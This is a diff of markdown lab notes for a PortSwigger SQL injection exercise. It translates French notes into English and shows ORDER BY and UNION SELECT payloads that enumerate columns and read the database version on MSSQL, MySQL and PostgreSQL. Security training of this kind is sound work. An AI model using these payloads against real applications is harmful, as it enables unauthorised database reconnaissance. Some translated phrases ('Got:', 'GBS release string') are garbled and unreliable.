@@ -1,36 +1,55 @@
 ---
+description: >-
+  DBMS Version Detection (MySQL, MSSQL, PostgreSQL) notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# DBMS Version Detection (MySQL, MSSQL, PostgreSQL)
 
-# Identification du SGBD et de sa version (MySQL / MSSQL / PostgreSQL)
-
-### SQL injection attack, querying the database type and version on MySQL and Microsoft
+### SQL Injection Attack, Querying the Database Type and Version on MySQL and Microsoft
 
 {% embed url="https://portswigger.net/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft" %}
 
-* **Contexte / vulnérabilité :** filtre `category` vulnérable à l’injection SQL; l’application concatène la valeur utilisateur dans la clause `WHERE`. Utiliser `ORDER BY` / `UNION` permet d’énumérer le nombre de colonnes puis d’extraire une valeur de version.
-* **But :** afficher la chaîne de version du SGBD.
-* **Méthodologie rapide :**
-  1.  **Déterminer le nombre de colonnes** :\
-      Payload :
+* **Context / Vulnerability:** `category` filter vulnerable to SQL injection; application concate the user value in `WHERE` clause. Using `ORDER BY` / `UNION` allows to enumerate the number of columns and then extract a version value.
+* **Got:** show the GBS release string.
+* **Quick Methodology:**
+1. **Determine the number of columns**:\
+Payload:
 
       ```sql
       ' ORDER BY 2-- -
       ' ORDER BY 3-- -
       ```
 
-      * (incrémenter l’indice jusqu’à provoquer une erreur pour trouver le nombre exact de colonnes).
-  2.  **Valider UNION** (choisir un `UNION SELECT` avec le même nombre de colonnes) :\
-      Exemple minimal 2 colonnes :
+* (increment the index until it causes an error to find the exact number of columns).
+2. **Valider UNION** (choose a `UNION SELECT` with the same number of columns): \
+Minimum example 2 columns:
 
       ```sql
       ' UNION SELECT '1','2'-- -
       ```
-  3.  **Récupérer la version** — utiliser la fonction/variable adaptée au moteur.
+3. **Recover version** — use the function/variable adapted to the engine.
 
-      **Payloads ciblés (exacts) :**
+**Target payloads:**
 
-      *   **Microsoft SQL Server (MSSQL)** — variable système : `@@version`
+* **Microsoft SQL Server (MSSQL)** — system variable: `@@version`
 
           ```sql
           ' UNION SELECT '1', @@version-- -
@@ -47,7 +66,7 @@ icon: database
           ' UNION SELECT '1', version()-- -
           ```
 
-> Adapter le nombre de colonnes et l’ordre des colonnes selon la requête vulnérable (ex. UNION SELECT NULL, version() si types différents). Utiliser NULL pour colonnes dont le type ne doit pas correspondre si nécessaire.
+> Adjust the number of columns and order of columns according to the vulnerable query (e.g. UNION SELECT NULL, version() if different types). Use NULL for columns whose type should not match if necessary.
 
-* **Interprétation :** la page affichera la chaîne renvoyée par `@@version` / `version()` (ex. `Microsoft SQL Server 2019 (RTM) - 15.x...`, `5.7.33-0ubuntu0.18.04.1`, `PostgreSQL 13.3 on x86_64-...`), permettant le fingerprinting du SGBD.
-* **Impact :** information disclosure utile pour cibler des exploits spécifiques à la version, augmentation du risque d’attaques postérieures.
+* **Interpretation:** The page will display the string returned by `@@version` / `version()` (e.g. `Microsoft SQL Server 2019 (RTM) - 15.x...`, `5.7.33-0ubuntu0.18.04.1`, `PostgreSQL 13.3 on x86_64-...`), allowing for the fingerprinting of the DBMS.
+* **Impact:** disclosure information useful for targeting version-specific exploits, increased risk of subsequent attacks.
